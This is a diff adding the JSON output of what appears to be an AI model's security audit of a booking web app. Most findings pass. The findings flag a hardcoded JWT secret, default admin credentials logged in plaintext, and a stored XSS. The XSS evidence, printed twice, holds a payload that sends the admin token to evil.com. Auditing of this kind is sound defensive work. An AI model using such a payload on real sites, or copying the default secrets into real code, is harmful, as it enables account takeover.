@@ -1,0 +1,125 @@
+{
+  "app": "emergent-booking-default",
+  "model": "z-ai/glm-4.6",
+  "dir": "emergent/booking-default",
+  "usage": {
+    "prompt_tokens": 9022,
+    "completion_tokens": 7006,
+    "total_tokens": 16028,
+    "cost": 0.01681232,
+    "is_byok": false,
+    "prompt_tokens_details": {
+      "cached_tokens": 8192,
+      "cache_write_tokens": 0,
+      "audio_tokens": 0,
+      "video_tokens": 0
+    },
+    "cost_details": {
+      "upstream_inference_cost": 0.01681232,
+      "upstream_inference_prompt_cost": 0.00139912,
+      "upstream_inference_completions_cost": 0.0154132
+    },
+    "completion_tokens_details": {
+      "reasoning_tokens": 5414,
+      "image_tokens": 0,
+      "audio_tokens": 0
+    }
+  },
+  "raw": "\n{\n  \"app\": \"emergent-booking-default\",\n  \"summary\": \"The app implements parameterized SQL, bcrypt password hashing, and route-level auth/admin guards correctly. However, it has a critical hardcoded JWT secret fallback and default admin credentials that allow full token forgery and admin impersonation, plus a stored XSS in the admin bookings view via unsanitized user name/email rendered through innerHTML.\",\n  \"findings\": [\n    {\n      \"test\": \"T1\",\n      \"title\": \"Route-level authentication guards present on all private endpoints\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/routes/slots.js, src/routes/bookings.js, src/routes/auth.js\",\n      \"evidence\": \"All data routes use authRequired: router.get('/', authRequired, ...) in slots.js:10; router.get('/mine', authRequired, ...) in bookings.js:8; router.post('/', authRequired, ...) in bookings.js:33; router.delete('/:id', authRequired, ...) in bookings.js:48. Only /api/auth/signup, /api/auth/login, and /api/health are public.\",\n      \"confidence\": 0.95\n    },\n    {\n      \"test\": \"T2\",\n      \"title\": \"Object lookups scoped to owner; no IDOR found\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/routes/bookings.js:8-20,48-57\",\n      \"evidence\": \"GET /api/bookings/mine filters WHERE b.user_id = ? with req.user.id. DELETE /api/bookings/:id checks booking.user_id !== req.user.id && !req.user.is_admin before deleting. POST /api/bookings uses req.user.id for insertion. GET /api/slots maps booked_by to booked_by_me boolean without leaking raw user_id.\",\n      \"confidence\": 0.9\n    },\n    {\n      \"test\": \"T3\",\n      \"title\": \"Admin routes guarded with adminRequired middleware\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/routes/slots.js:31,44; src/routes/bookings.js:23\",\n      \"evidence\": \"POST /api/slots and DELETE /api/slots/:id use authRequired + adminRequired. GET /api/bookings (all) uses authRequired + adminRequired. adminRequired checks req.user.is_admin and returns 403 if false. Note: admin escalation is still possible via JWT forgery due to hardcoded secret (see T4).\",\n      \"confidence\": 0.85\n    },\n    {\n      \"test\": \"T4\",\n      \"title\": \"Hardcoded JWT secret fallback and default admin credentials\",\n      \"status\": \"vulnerable\",\n      \"severity\": \"critical\",\n      \"location\": \"src/auth.js:3; src/db.js:22-23\",\n      \"evidence\": \"src/auth.js: const JWT_SECRET = process.env.JWT_SECRET || 'change-me-in-production-please'; — if env var unset, attacker can forge arbitrary JWTs including is_admin:true. src/db.js: const adminPassword = process.env.ADMIN_PASSWORD || 'admin123'; with adminEmail default 'admin@test.com'. Both secrets are committed in source, enabling full authentication bypass and admin impersonation.\",\n      \"confidence\": 0.97\n    },\n    {\n      \"test\": \"T5\",\n      \"title\": \"All SQL queries use parameterized prepared statements\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/db.js, src/routes/auth.js, src/routes/bookings.js, src/routes/slots.js\",\n      \"evidence\": \"All queries use db.prepare('... WHERE col = ?').get/run pattern with placeholder binding. No string concatenation or template-literal interpolation into SQL found. Example: db.prepare('INSERT INTO bookings (slot_id, user_id) VALUES (?, ?)').run(slot_id, req.user.id).\",\n      \"confidence\": 0.95\n    },\n    {\n      \"test\": \"T6\",\n      \"title\": \"Stored XSS via innerHTML rendering user name/email in admin bookings view\",\n      \"status\": \"vulnerable\",\n      \"severity\": \"high\",\n      \"location\": \"public/app.js:loadAllBookings (~line 170)\",\n      \"evidence\": \"el.innerHTML = `...${b.duration_min} min · ${b.name} &lt;${b.email}&gt;...` — b.name and b.email come from user signup data (no server-side HTML escaping or email format validation). A user registers with name like <img src=x onerror=fetch('https://evil.com?t='+localStorage.getItem('token'))>, books a slot, and when admin views All Bookings the payload executes via innerHTML, stealing the admin JWT from localStorage. This is stored XSS reaching another user (admin).\",\n      \"confidence\": 0.92\n    },\n    {\n      \"test\": \"T7\",\n      \"title\": \"Passwords hashed with bcrypt (cost factor 10)\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/routes/auth.js:16; src/routes/auth.js:28; src/db.js:25\",\n      \"evidence\": \"Signup: bcrypt.hashSync(password, 10). Login: bcrypt.compareSync(password, user.password_hash). Seed admin: bcrypt.hashSync(adminPassword, 10). No plaintext password storage found.\",\n      \"confidence\": 0.95\n    },\n    {\n      \"test\": \"T8\",\n      \"title\": \"Admin credentials logged to console on seed\",\n      \"status\": \"vulnerable\",\n      \"severity\": \"medium\",\n      \"location\": \"src/db.js:29\",\n      \"evidence\": \"console.log(`[seed] admin user created: ${adminEmail} / ${adminPassword}`) — prints plaintext admin email and password to server logs. Combined with default credentials (admin@test.com / admin123), this exposes credentials in any log aggregation. Error handler (server.js:24) correctly returns generic 'Internal server error' to client without stack trace.\",\n      \"confidence\": 0.9\n    },\n    {\n      \"test\": \"T9\",\n      \"title\": \"Dependencies appear current with no obvious known-vulnerable packages\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"package.\",\n      \"evidence\": \"webtoken ^9.0.2 (fixes alg:none), express ^4.21.2, better-sqlite3 ^11.3.0, bcryptjs ^2.4.3, cookie-parser ^1.4.7. Note: cookie-parser is listed as dependency but never imported/used in server.js (unused dependency, not a vulnerability). Cannot run npm audit for full check.\",\n      \"confidence\": 0.7\n    },\n    {\n      \"test\": \"SESS\",\n      \"title\": \"JWT-based auth issues new token on login; no session fixation risk\",\n      \"status\": \"pass\",\n      \"severity\": \"info\",\n      \"location\": \"src/routes/auth.js:24,38; public/app.js:login handler\",\n      \"evidence\": \"App uses stateless JWT in localStorage, not server-side sessions. signToken() always mints a fresh JWT on both login and signup. Client replaces localStorage token on auth. No session ID reuse or fixation vector exists. Note: JWT in localStorage is XSS-exfiltrable (see T6).\",\n      \"confidence\": 0.85\n    }\n  ]\n}\n",
+  "findings": {
+    "app": "emergent-booking-default",
+    "summary": "The app implements parameterized SQL, bcrypt password hashing, and route-level auth/admin guards correctly. However, it has a critical hardcoded JWT secret fallback and default admin credentials that allow full token forgery and admin impersonation, plus a stored XSS in the admin bookings view via unsanitized user name/email rendered through innerHTML.",
+    "findings": [
+      {
+        "test": "T1",
+        "title": "Route-level authentication guards present on all private endpoints",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/routes/slots.js, src/routes/bookings.js, src/routes/auth.js",
+        "evidence": "All data routes use authRequired: router.get('/', authRequired, ...) in slots.js:10; router.get('/mine', authRequired, ...) in bookings.js:8; router.post('/', authRequired, ...) in bookings.js:33; router.delete('/:id', authRequired, ...) in bookings.js:48. Only /api/auth/signup, /api/auth/login, and /api/health are public.",
+        "confidence": 0.95
+      },
+      {
+        "test": "T2",
+        "title": "Object lookups scoped to owner; no IDOR found",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/routes/bookings.js:8-20,48-57",
+        "evidence": "GET /api/bookings/mine filters WHERE b.user_id = ? with req.user.id. DELETE /api/bookings/:id checks booking.user_id !== req.user.id && !req.user.is_admin before deleting. POST /api/bookings uses req.user.id for insertion. GET /api/slots maps booked_by to booked_by_me boolean without leaking raw user_id.",
+        "confidence": 0.9
+      },
+      {
+        "test": "T3",
+        "title": "Admin routes guarded with adminRequired middleware",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/routes/slots.js:31,44; src/routes/bookings.js:23",
+        "evidence": "POST /api/slots and DELETE /api/slots/:id use authRequired + adminRequired. GET /api/bookings (all) uses authRequired + adminRequired. adminRequired checks req.user.is_admin and returns 403 if false. Note: admin escalation is still possible via JWT forgery due to hardcoded secret (see T4).",
+        "confidence": 0.85
+      },
+      {
+        "test": "T4",
+        "title": "Hardcoded JWT secret fallback and default admin credentials",
+        "status": "vulnerable",
+        "severity": "critical",
+        "location": "src/auth.js:3; src/db.js:22-23",
+        "evidence": "src/auth.js: const JWT_SECRET = process.env.JWT_SECRET || 'change-me-in-production-please'; — if env var unset, attacker can forge arbitrary JWTs including is_admin:true. src/db.js: const adminPassword = process.env.ADMIN_PASSWORD || 'admin123'; with adminEmail default 'admin@test.com'. Both secrets are committed in source, enabling full authentication bypass and admin impersonation.",
+        "confidence": 0.97
+      },
+      {
+        "test": "T5",
+        "title": "All SQL queries use parameterized prepared statements",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/db.js, src/routes/auth.js, src/routes/bookings.js, src/routes/slots.js",
+        "evidence": "All queries use db.prepare('... WHERE col = ?').get/run pattern with placeholder binding. No string concatenation or template-literal interpolation into SQL found. Example: db.prepare('INSERT INTO bookings (slot_id, user_id) VALUES (?, ?)').run(slot_id, req.user.id).",
+        "confidence": 0.95
+      },
+      {
+        "test": "T6",
+        "title": "Stored XSS via innerHTML rendering user name/email in admin bookings view",
+        "status": "vulnerable",
+        "severity": "high",
+        "location": "public/app.js:loadAllBookings (~line 170)",
+        "evidence": "el.innerHTML = `...${b.duration_min} min · ${b.name} &lt;${b.email}&gt;...` — b.name and b.email come from user signup data (no server-side HTML escaping or email format validation). A user registers with name like <img src=x onerror=fetch('https://evil.com?t='+localStorage.getItem('token'))>, books a slot, and when admin views All Bookings the payload executes via innerHTML, stealing the admin JWT from localStorage. This is stored XSS reaching another user (admin).",
+        "confidence": 0.92
+      },
+      {
+        "test": "T7",
+        "title": "Passwords hashed with bcrypt (cost factor 10)",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/routes/auth.js:16; src/routes/auth.js:28; src/db.js:25",
+        "evidence": "Signup: bcrypt.hashSync(password, 10). Login: bcrypt.compareSync(password, user.password_hash). Seed admin: bcrypt.hashSync(adminPassword, 10). No plaintext password storage found.",
+        "confidence": 0.95
+      },
+      {
+        "test": "T8",
+        "title": "Admin credentials logged to console on seed",
+        "status": "vulnerable",
+        "severity": "medium",
+        "location": "src/db.js:29",
+        "evidence": "console.log(`[seed] admin user created: ${adminEmail} / ${adminPassword}`) — prints plaintext admin email and password to server logs. Combined with default credentials (admin@test.com / admin123), this exposes credentials in any log aggregation. Error handler (server.js:24) correctly returns generic 'Internal server error' to client without stack trace.",
+        "confidence": 0.9
+      },
+      {
+        "test": "T9",
+        "title": "Dependencies appear current with no obvious known-vulnerable packages",
+        "status": "pass",
+        "severity": "info",
+        "location": "package.",
+        "evidence": "webtoken ^9.0.2 (fixes alg:none), express ^4.21.2, better-sqlite3 ^11.3.0, bcryptjs ^2.4.3, cookie-parser ^1.4.7. Note: cookie-parser is listed as dependency but never imported/used in server.js (unused dependency, not a vulnerability). Cannot run npm audit for full check.",
+        "confidence": 0.7
+      },
+      {
+        "test": "SESS",
+        "title": "JWT-based auth issues new token on login; no session fixation risk",
+        "status": "pass",
+        "severity": "info",
+        "location": "src/routes/auth.js:24,38; public/app.js:login handler",
+        "evidence": "App uses stateless JWT in localStorage, not server-side sessions. signToken() always mints a fresh JWT on both login and signup. Client replaces localStorage token on auth. No session ID reuse or fixation vector exists. Note: JWT in localStorage is XSS-exfiltrable (see T6).",
+        "confidence": 0.85
+      }
+    ]
+  }
+}
